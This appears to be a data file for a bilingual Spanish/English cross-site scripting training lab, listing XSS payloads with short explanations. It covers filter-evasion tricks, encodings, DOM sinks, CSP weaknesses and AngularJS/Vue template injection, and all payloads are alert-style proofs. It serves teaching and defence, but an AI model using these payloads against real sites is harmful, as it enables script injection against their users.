+poly|html,textarea,title,style,jssq,jsdq ::: </textarea></title></style></script><svg/onload=alert(1)> ::: Cierra a la vez textarea, title, style y script. ::: Closes textarea, title, style and script at once.
+poly|html,cmt,dq,sq,unq,textarea,title,style,jssq,jsdq ::: -->'"></textarea></title></style></script><svg/onload=alert(1)> ::: Añade el cierre de comentario y de comillas. ::: Adds the comment and quote closers.
+poly|url,html,dq ::: javascript:alert(1)//"><svg/onload=alert(1)> ::: Un enlace que funciona como URL y escapa del atributo si no lo es. ::: A link that works as a URL and escapes the attribute if it is not.
+poly|jssq,dq,html,sq ::: '-alert(1)-'"><svg/onload=alert(1)> ::: Sirve dentro de una cadena JS con comillas simples y en HTML. ::: Works inside a single-quoted JS string and in HTML.
+poly|jsdq,dq,html ::: ";alert(1)//'><svg/onload=alert(1)> ::: Cadena JS con comillas dobles, atributo y cuerpo. ::: Double-quoted JS string, attribute and body.
+poly|tpl,jssq,html ::: `-alert(1)-`'"></script><svg/onload=alert(1)> ::: Plantilla, cadena y HTML en una sola entrada. ::: Template, string and HTML in a single input.
+
+# ---------- case · mayúsculas, separadores y comentarios ----------
+case|html ::: <ScRiPt>alert(1)</sCrIpT> ::: Las etiquetas HTML no distinguen mayúsculas. ::: HTML tags are case-insensitive.
+case|html ::: <IMG SRC=x ONERROR=alert(1)> ::: También los nombres de atributo. ::: Attribute names too.
+case|html ::: <Svg OnLoAd=alert(1)> ::: Mayúsculas mezcladas en SVG. ::: Mixed case in SVG.
+case|html ::: <img/src="x"/onerror=alert(1)> ::: La barra separa atributos igual que un espacio, siempre que el valor anterior esté entre comillas. ::: The slash separates attributes just like a space, as long as the previous value is quoted.
+case|html ::: <img/src/onerror=alert(1)> ::: Un src sin valor también provoca el error. ::: A src with no value also triggers the error.
+case|html ::: <img src="x"onerror="alert(1)"> ::: Tras un valor entrecomillado no hace falta separador. ::: After a quoted value no separator is needed.
+case|html ::: <img src='x'onerror='alert(1)'> ::: Lo mismo con comillas simples. ::: The same with single quotes.
+case|html ::: <img src=x onerror = alert(1)> ::: Espacios alrededor del igual. ::: Spaces around the equals sign.
+case|html ::: <img src=x onerror="alert(1)" > ::: Espacio antes de cerrar la etiqueta. ::: A space before closing the tag.
+case|html ::: <img src=x onerror=alert(1)//> ::: La barra final se vuelve parte del valor; el // comenta el resto. ::: The trailing slash becomes part of the value; // comments out the rest.
+case|html ::: <img src=x onerror="/*x*/alert(1)"> ::: Comentario dentro del manejador. ::: A comment inside the handler.
+case|html ::: <img src=x onerror="alert/**/(1)"> ::: Comentario entre el nombre y los paréntesis. ::: A comment between the name and the parentheses.
+case|html ::: <img src=x onerror="alert(1);//"> ::: Punto y coma y comentario final. ::: Semicolon and trailing comment.
+case|html ::: <svg/onload=alert(1)//> ::: SVG con comentario final. ::: SVG with a trailing comment.
+case|html ::: <img src=x onerror=alert(1) > ::: Espacios sobrantes. ::: Extra spaces.
+case|html ::: <a href="javascript:alert(1)" onclick="alert(2)">x</a> ::: Dos vías en el mismo enlace. ::: Two paths in the same link.
+
+# ---------- filter · contra filtros de etiquetas, eventos y espacios ----------
+filter|nostripcs ::: <ScRiPt>alert(1)</ScRiPt> ::: El filtro solo busca «script» en minúsculas. ::: The filter only looks for lowercase «script».
+filter|nostripcs ::: <SCRIPT>alert(1)</SCRIPT> ::: Todo en mayúsculas. ::: All uppercase.
+filter|nostrip ::: <scr<script>ipt>alert(1)</scr</script>ipt> ::: El filtro borra una pasada y lo que queda forma otra etiqueta. ::: The filter removes once and what is left forms another tag.
+filter|nostrip ::: <img src=x onerror=alert(1)> ::: Otra etiqueta distinta de script. ::: A tag other than script.
+filter|nostrip ::: <svg onload=alert(1)> ::: SVG en lugar de script. ::: SVG instead of script.
+filter|nostrip ::: <details open ontoggle=alert(1)> ::: details en lugar de script. ::: details instead of script.
+filter|blocktags ::: <details open ontoggle=alert(1)> ::: La lista negra no conoce details. ::: The blocklist does not know details.
+filter|blocktags ::: <input autofocus onfocus=alert(1)> ::: Un campo con autofocus. ::: A field with autofocus.
+filter|blocktags ::: <body onload=alert(1)> ::: body no está en la lista. ::: body is not on the list.
+filter|blocktags ::: <video src=x onerror=alert(1)> ::: Medios en lugar de imagen. ::: Media instead of image.
+filter|blocktags ::: <audio src=x onerror=alert(1)> ::: Audio. ::: Audio.
+filter|blocktags ::: <math><mi onmouseover=alert(1)>x</mi></math> ::: MathML. ::: MathML.
+filter|blocktags ::: <object data=x onerror=alert(1)> ::: object. ::: object.
+filter|blocktags ::: <style onload=alert(1)></style> ::: style. ::: style.
+filter|blocktags ::: <link rel=stylesheet href=x onerror=alert(1)> ::: link. ::: link.
+filter|blocktags ::: <button onclick=alert(1)>x</button> ::: Un botón que alguien pulsará. ::: A button someone will press.
+filter|blocktags ::: <a href=javascript:alert(1)>x</a> ::: Un enlace javascript:. ::: A javascript: link.
+filter|blocktags ::: <select autofocus onfocus=alert(1)> ::: Un desplegable con autofocus. ::: A dropdown with autofocus.
+filter|blocktags ::: <textarea autofocus onfocus=alert(1)> ::: Un área de texto con autofocus. ::: A textarea with autofocus.
+filter|blocktags ::: <image src=x onerror=alert(1)> ::: El filtro no ve «image», pero el analizador HTML la convierte en img. ::: The filter does not see «image», but the HTML parser turns it into img.
+filter|noevents ::: <input autofocus onfocusin=alert(1)> ::: onfocusin no está en la lista. ::: onfocusin is not on the list.
+filter|noevents ::: <div onpointerenter=alert(1)>x</div> ::: pointerenter, no pointerover. ::: pointerenter, not pointerover.
+filter|noevents ::: <svg><animate onbegin=alert(1) attributeName=x dur=1s></svg> ::: Eventos SMIL. ::: SMIL events.
+filter|noevents ::: <video onloadstart=alert(1) src=x></video> ::: loadstart. ::: loadstart.
+filter|noevents ::: <body onpageshow=alert(1)> ::: pageshow. ::: pageshow.
+filter|noevents ::: <div onmouseout=alert(1)>x</div> ::: mouseout en lugar de mouseover. ::: mouseout instead of mouseover.
+filter|noevents ::: <div onmousemove=alert(1)>x</div> ::: mousemove. ::: mousemove.
+filter|noevents ::: <div oncontextmenu=alert(1)>x</div> ::: Menú contextual. ::: Context menu.
+filter|noevents ::: <div ondblclick=alert(1)>x</div> ::: Doble clic. ::: Double click.
+filter|noevents ::: <div onwheel=alert(1)>x</div> ::: Rueda. ::: Wheel.
+filter|noevents ::: <a href=javascript:alert(1)>x</a> ::: Sin eventos: el esquema javascript:. ::: No events: the javascript: scheme.
+filter|noonspace ::: <svg/onload=alert(1)> ::: El filtro exige un espacio antes de on…=; la barra lo evita. ::: The filter requires a space before on…=; the slash avoids it.
+filter|noonspace ::: <img src="x"/onerror=alert(1)> ::: Barra tras un valor entrecomillado: separa el atributo sin espacio. ::: A slash after a quoted value separates the attribute with no space.
+filter|noonspace ::: <img src="x"onerror=alert(1)> ::: Sin separador tras las comillas. ::: No separator after the quote.
+filter|nospace ::: <svg/onload=alert(1)> ::: Sin espacios: la barra separa. ::: No spaces: the slash separates.
+filter|nospace ::: <img/src="x"/onerror=alert(1)> ::: Barras entre atributos, con el valor entrecomillado. ::: Slashes between attributes, with the value quoted.
+filter|nospace ::: <img/src/onerror=alert(1)> ::: Atributos sin valor. ::: Valueless attributes.
+filter|nospace ::: <body/onload=alert(1)> ::: body con barra. ::: body with a slash.
+filter|nospace ::: <input/autofocus/onfocus=alert(1)> ::: Barras entre atributos. ::: Slashes between attributes.
+filter|nospace ::: <details/open/ontoggle=alert(1)> ::: details sin espacios. ::: details without spaces.
+filter|nospace ::: <script>alert(1)</script> ::: Sin atributos no hay espacio que filtrar. ::: With no attributes there is no space to filter.
+filter|nospace ::: <select/autofocus/onfocus=alert(1)> ::: select con barras. ::: select with slashes.
+filter|nospace ::: <script/src=data:,alert(1)></script> ::: script con barra y data:. ::: script with a slash and data:.
+filter|nospaceon ::: <svg/id="a"onload=alert(1)> ::: Si también se borra «/on…», las comillas bastan como separador. ::: If «/on…» is also removed, quotes are enough as a separator.
+filter|nospaceon ::: <img/src="x"onerror=alert(1)> ::: Lo mismo con una imagen. ::: The same with an image.
+filter|nospaceon ::: <script>alert(1)</script> ::: Sin atributos no hay nada que quitar. ::: With no attributes there is nothing to remove.
+
+# ---------- alt · sin paréntesis, sin palabras, sin comillas ----------
+alt|noparen ::: <img src=x onerror=alert`1`> ::: La plantilla etiquetada llama a la función sin paréntesis. ::: A tagged template calls the function without parentheses.
+alt|noparen ::: <script>alert`1`</script> ::: Lo mismo en un bloque script. ::: The same in a script block.
+alt|noparen ::: <img src=x onerror="window.onerror=alert;throw 1"> ::: Asigna alert al manejador de errores de window y lanza uno: throw no necesita paréntesis. ::: Assign alert to window's error handler and throw one: throw needs no parentheses.
+alt|noparen ::: <svg onload="window.onerror=alert;throw 1337"> ::: En SVG y con otro valor. ::: In SVG and with another value.
+alt|noparen ::: <img src=x onerror="{window.onerror=alert}throw 1"> ::: Con un bloque en lugar de punto y coma. ::: With a block instead of a semicolon.
+alt|noparen ::: <script>{onerror=alert}throw 1</script> ::: En un bloque script. ::: In a script block.
+alt|noparen ::: <script>onerror=alert;throw 1</script> ::: La versión más corta. ::: The shortest version.
+alt|noparen ::: <img src=x onerror=alert`document.domain`> ::: La plantilla etiquetada con otra cadena. ::: The tagged template with another string.
+alt|noparen ::: <script>setTimeout`alert\x281\x29`</script> ::: Los paréntesis llegan como \x28 y \x29, que el filtro no ve. ::: The parentheses arrive as \x28 and \x29, which the filter does not see.
+alt|noparentick ::: <img src=x onerror="window.onerror=alert;throw 1"> ::: Sin paréntesis ni backticks: el manejador de errores de window. ::: No parentheses or backticks: window's error handler.
+alt|noparentick ::: <svg onload="{window.onerror=alert}throw 1"> ::: En SVG y con bloque. ::: In SVG with a block.
+alt|noparentick ::: <script>{onerror=alert}throw 1</script> ::: Bloque script. ::: Script block.
+alt|noword ::: <img src=x onerror=print()> ::: Otra función de prueba que el filtro no nombra. ::: Another proof function the filter does not name.
+alt|noword ::: <img src=x onerror=solved()> ::: solved(), la función del laboratorio. ::: solved(), the lab's function.
+alt|noword ::: <img src=x onerror=window['al'+'ert'](1)> ::: El nombre partido en dos cadenas. ::: The name split in two strings.
+alt|noword ::: <img src=x onerror=self['con'+'firm'](1)> ::: Lo mismo con self y confirm. ::: The same with self and confirm.
+alt|noword ::: <img src=x onerror=\u0061lert(1)> ::: Escape Unicode en el identificador. ::: A Unicode escape in the identifier.
+alt|noword ::: <img src=x onerror=&#97;lert(1)> ::: Entidad HTML que el navegador decodifica antes de ejecutar. ::: An HTML entity the browser decodes before running.
+alt|noword ::: <img src=x onerror=eval(atob('YWxlcnQoMSk='))> ::: El código en base64 y atob para recuperarlo. ::: The code in base64 and atob to recover it.
+alt|noword ::: <img src=x onerror=[1].find(print)> ::: Pasa la función como callback: find la llama. ::: Pass the function as a callback: find calls it.
+alt|noword ::: <img src=x onerror=print.call()> ::: Function.prototype.call. ::: Function.prototype.call.
+alt|noword ::: <img src=x onerror=print.apply()> ::: Function.prototype.apply. ::: Function.prototype.apply.
+alt|noword ::: <img src=x onerror=print.bind()()> ::: bind devuelve una función nueva que se llama a continuación. ::: bind returns a new function that is then called.
+alt|noword ::: <img src=x onerror=[print][0]()> ::: Función guardada en un array. ::: Function stored in an array.
+alt|noword ::: <img src=x onerror=(0,print)()> ::: El operador coma desvincula el this. ::: The comma operator detaches this.
+alt|noword2 ::: <img src=x onerror=[].constructor.constructor('al'+'ert(1)')()> ::: El constructor de Function compila texto sin nombrar nada prohibido. ::: The Function constructor compiles text without naming anything forbidden.
+alt|noword2 ::: <img src=x onerror=this.ownerDocument.defaultView['al'+'ert'](1)> ::: defaultView devuelve window sin escribir la palabra. ::: defaultView returns window without writing the word.
+alt|noword2 ::: <img src=x onerror=document.defaultView['al'+'ert'](1)> ::: Más corto, con document. ::: Shorter, through document.
+alt|noword2 ::: <img src=x onerror=frames['al'+'ert'](1)> ::: frames es otro nombre de window. ::: frames is another name for window.
+alt|noword2 ::: <img src=x onerror="(()=>{}).constructor('al'+'ert(1)')()"> ::: El constructor de una función flecha (el valor va entre comillas porque lleva >). ::: The constructor of an arrow function (the value is quoted because it contains >).
+alt|noword2 ::: <img src=x onerror=\u0061lert(1)> ::: El escape Unicode esquiva la comparación de texto. ::: The Unicode escape dodges text comparison.
+alt|noword2 ::: <img src=x onerror=al\u0065rt(1)> ::: Escape en medio de la palabra. ::: Escape in the middle of the word.
+alt|noword2 ::: <img src=x onerror=Object.constructor('al'+'ert(1)')()> ::: Object.constructor es Function. ::: Object.constructor is Function.
+alt|noword2 ::: <img src=x onerror=[].at.constructor('al'+'ert(1)')()> ::: Constructor de un método. ::: Constructor of a method.
+alt|noquote ::: <img src=x onerror=alert(String.fromCharCode(88,83,83))> ::: Construye el texto con códigos de carácter. ::: Build the text from character codes.
+alt|noquote ::: <img src=x onerror=alert(/xss/.source)> ::: Una expresión regular guarda el texto sin comillas. ::: A regular expression holds the text without quotes.
+alt|noquote ::: <svg onload=alert(/xss/.source)> ::: Lo mismo en SVG. ::: The same in SVG.
+alt|noquote ::: <img src=x onerror=eval(/alert(1)/.source)> ::: Ejecuta el código guardado en una regex. ::: Run the code stored in a regex.
+alt|noquote ::: <img src=x onerror=Function(/alert(1)/.source)()> ::: Con Function. ::: With Function.
+alt|noquote ::: <img src=x onerror=alert(1)> ::: Si no necesitas texto, las comillas sobran. ::: If you need no text, quotes are unnecessary.
+
+# ---------- enc · codificaciones y entidades ----------
+enc|html ::: <img src=x onerror=&#97;lert(1)> ::: Entidad decimal: el atributo se decodifica antes de ejecutar el JavaScript. ::: Decimal entity: the attribute is decoded before JavaScript runs.
+enc|html ::: <img src=x onerror=&#x61;lert(1)> ::: Entidad hexadecimal. ::: Hexadecimal entity.
+enc|html ::: <img src=x onerror="&#97;&#108;&#101;&#114;&#116;&#40;1&#41;"> ::: Todo el código en entidades. ::: The whole code as entities.
+enc|html ::: <img src=x onerror=alert&#40;1&#41;> ::: Solo los paréntesis. ::: Only the parentheses.
+enc|html ::: <img src=x onerror=alert&lpar;1&rpar;> ::: Entidades con nombre para los paréntesis. ::: Named entities for the parentheses.
+enc|html ::: <img src=x onerror=&#0000097lert(1)> ::: Ceros a la izquierda. ::: Leading zeros.
+enc|html ::: <img src=x onerror=&#97lert(1)> ::: Sin punto y coma final: el navegador lo tolera. ::: No trailing semicolon: the browser tolerates it.
+enc|html ::: <img src=x onerror=\u0061lert(1)> ::: Escape Unicode de JavaScript en el nombre. ::: JavaScript Unicode escape in the name.
+enc|html ::: <img src=x onerror=\u{61}lert(1)> ::: Escape Unicode con llaves. ::: Unicode escape with braces.
+enc|html ::: <img src=x onerror=al\u0065rt(1)> ::: Escape en medio del nombre. ::: Escape in the middle of the name.
+enc|html ::: <img src=x onerror=eval('\x61lert(1)')> ::: Escape hexadecimal dentro de una cadena. ::: Hexadecimal escape inside a string.
+enc|html ::: <img src=x onerror=eval('\141lert(1)')> ::: Escape octal. ::: Octal escape.
+enc|html ::: <img src=x onerror=eval(atob('YWxlcnQoMSk='))> ::: Base64 con atob. ::: Base64 with atob.
+enc|html ::: <img src=x onerror=Function('al'+'ert(1)')()> ::: Texto partido y Function. ::: Split text and Function.
+enc|html ::: <img src=x onerror=eval(String.fromCharCode(97,108,101,114,116,40,49,41))> ::: Códigos de carácter. ::: Character codes.
+enc|html ::: <img src=x onerror=eval(decodeURIComponent('%61lert(1)'))> ::: Codificación porcentual con decodeURIComponent. ::: Percent-encoding with decodeURIComponent.
+enc|html ::: <img src=x onerror=eval(unescape('%61lert(1)'))> ::: unescape, la función antigua. ::: unescape, the old function.
+enc|html ::: <img src=x onerror=[].constructor.constructor('alert(1)')()> ::: Constructor de Function. ::: Function constructor.
+enc|html ::: <img src=x onerror=window['al'+'ert'](1)> ::: Acceso por nombre calculado. ::: Access by computed name.
+enc|html! ::: <img src=x onerror=top.alert(1)> ::: Ejemplo negativo: en el laboratorio, top pertenece a otro origen y está bloqueado. ::: Negative example: in the lab, top belongs to another origin and is blocked.
+enc|dec ::: %3Csvg%20onload%3Dalert(1)%3E ::: Si el servidor decodifica después de filtrar, el filtro nunca ve < ni >. ::: If the server decodes after filtering, the filter never sees < or >.
+enc|dec ::: %3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E ::: Con una imagen. ::: With an image.
+enc|dec ::: %3Cscript%3Ealert(1)%3C%2Fscript%3E ::: Con un bloque script. ::: With a script block.
+enc|dec2 ::: %253Csvg%2520onload%253Dalert(1)%253E ::: Doble codificación para dos decodificaciones. ::: Double encoding for two decodings.
+enc|dec2 ::: %253Cimg%2520src%253Dx%2520onerror%253Dalert(1)%253E ::: Imagen con doble codificación. ::: Image with double encoding.
+
+# ---------- dom · sumideros del DOM ----------
+dom|inner ::: <img src=x onerror=alert(1)> ::: innerHTML crea el elemento y la imagen que falla ejecuta onerror. ::: innerHTML creates the element and the failing image runs onerror.
+dom|inner ::: <svg onload=alert(1)> ::: SVG por innerHTML. ::: SVG through innerHTML.
+dom|inner ::: <details open ontoggle=alert(1)> ::: details por innerHTML. ::: details through innerHTML.
+dom|inner ::: <input autofocus onfocus=alert(1)> ::: autofocus por innerHTML. ::: autofocus through innerHTML.
+dom|inner ::: <video src=x onerror=alert(1)> ::: Medios por innerHTML. ::: Media through innerHTML.
+dom|inner ::: <iframe onload=alert(1)> ::: Marco por innerHTML. ::: Frame through innerHTML.
+dom|inner! ::: <script>alert(1)</script> ::: Ejemplo negativo: un script insertado con innerHTML no se ejecuta. ::: Negative example: a script inserted through innerHTML does not run.
+dom|inner! ::: <svg><script>alert(1)</script></svg> ::: Ejemplo negativo: tampoco dentro de SVG. ::: Negative example: nor inside SVG.
+dom|text! ::: <img src=x onerror=alert(1)> ::: Ejemplo negativo: textContent trata el texto como texto; es el sumidero seguro. ::: Negative example: textContent treats text as text; it is the safe sink.
+dom|outer ::: <img src=x onerror=alert(1)> ::: outerHTML sustituye el elemento entero y analiza el HTML nuevo. ::: outerHTML replaces the whole element and parses the new HTML.
+dom|outer ::: <svg onload=alert(1)> ::: SVG por outerHTML. ::: SVG through outerHTML.
+dom|adjacent ::: <img src=x onerror=alert(1)> ::: insertAdjacentHTML analiza HTML igual que innerHTML. ::: insertAdjacentHTML parses HTML just like innerHTML.
+dom|adjacent ::: <svg onload=alert(1)> ::: SVG por insertAdjacentHTML. ::: SVG through insertAdjacentHTML.
+dom|write ::: <script>alert(1)</script> ::: document.write sí ejecuta los scripts que escribe. ::: document.write does run the scripts it writes.
+dom|write ::: <img src=x onerror=alert(1)> ::: Imagen por document.write. ::: Image through document.write.
+dom|write ::: <svg onload=alert(1)> ::: SVG por document.write. ::: SVG through document.write.
+dom|write ::: <script src=data:,alert(1)></script> ::: Script con origen data: por document.write. ::: Script with a data: source through document.write.
+dom|eval ::: ";alert(1);" ::: eval compila texto como código: sal de la cadena. ::: eval compiles text as code: break out of the string.
+dom|st ::: ');alert(1)// ::: setTimeout con cadena. ::: setTimeout with a string.
+dom|fn ::: "+alert(1)+" ::: new Function con texto armado: sal de la cadena con una concatenación. ::: new Function with a built text: leave the string with a concatenation.
+
+# ---------- csp · políticas y su evaluación ----------
+csp|cspinline ::: <img src=x onerror=alert(1)> ::: Con 'unsafe-inline' los eventos en línea siguen funcionando: la CSP no frena nada. ::: With 'unsafe-inline' inline events keep working: the CSP stops nothing.
+csp|cspdata ::: <script src="data:text/javascript,alert(1)"></script> ::: script-src con data: permite scripts cuyo código va en la URL. ::: script-src with data: allows scripts whose code is in the URL.
+csp|cspnonce ::: <script nonce=aurora2024>alert(1)</script> ::: Un nonce fijo se lee en el código fuente y se reutiliza. ::: A fixed nonce is read from the source and reused.
+csp|cspgadget ::: <div id="widget" data-src="data:text/javascript,alert(1)"></div> ::: Con strict-dynamic, un script de confianza que lee del DOM carga lo que tú pongas. ::: With strict-dynamic, a trusted script that reads the DOM loads whatever you put there.
+csp|info ::: script-src 'unsafe-inline' ::: Política débil: permite cualquier script y evento en línea. ::: Weak policy: allows any inline script and event.
+csp|info ::: script-src 'self' 'unsafe-eval' ::: Permite eval, setTimeout con cadena y Function: los sumideros de código quedan abiertos. ::: Allows eval, setTimeout with strings and Function: code sinks stay open.
+csp|info ::: script-src * ::: Un comodín deja cargar scripts de cualquier sitio. ::: A wildcard lets scripts load from anywhere.
+csp|info ::: script-src data: ::: data: equivale a permitir scripts en línea. ::: data: amounts to allowing inline scripts.
+csp|info ::: script-src 'nonce-fijo' ::: Un nonce que no cambia en cada respuesta no protege. ::: A nonce that does not change on every response protects nothing.
+csp|info ::: default-src 'self' ::: Sin object-src ni base-uri, quedan abiertos <object> y <base>. ::: Without object-src and base-uri, <object> and <base> stay open.
+csp|info ::: script-src 'nonce-{aleatorio}' 'strict-dynamic'; object-src 'none'; base-uri 'none' ::: La forma de partida de una política estricta: nonce aleatorio, strict-dynamic y las dos puertas cerradas. ::: The starting shape of a strict policy: random nonce, strict-dynamic and both doors closed.
+
+# ---------- fw · frameworks de plantillas del cliente ----------
+fw|info ::: {{constructor.constructor('alert(1)')()}} ::: Inyección en plantillas de AngularJS 1.x cuando el HTML con {{ }} lo analiza el framework. ::: Template injection in AngularJS 1.x when the framework parses HTML containing {{ }}.
+fw|info ::: {{$on.constructor('alert(1)')()}} ::: Otra ruta hasta el constructor de Function en AngularJS. ::: Another path to the Function constructor in AngularJS.
+fw|info ::: {{_c.constructor('alert(1)')()}} ::: Plantillas de Vue 2 compiladas en el cliente. ::: Vue 2 templates compiled on the client.
+fw|info ::: {{_openBlock.constructor('alert(1)')()}} ::: Plantillas de Vue 3 compiladas en el cliente. ::: Vue 3 templates compiled on the client.
+fw|info ::: <img src=x onerror=alert(1)> ::: React (dangerouslySetInnerHTML), Svelte ({@html}) y Vue (v-html) insertan HTML en bruto: el payload es el mismo que con innerHTML. ::: React (dangerouslySetInnerHTML), Svelte ({@html}) and Vue (v-html) insert raw HTML: the payload is the same as with innerHTML.
+fw|info ::: javascript:alert(1) ::: En un href enlazado desde datos (React, Vue, Angular), el esquema javascript: sigue ejecutando al pulsar. ::: In an href bound from data (React, Vue, Angular), the javascript: scheme still runs on click.
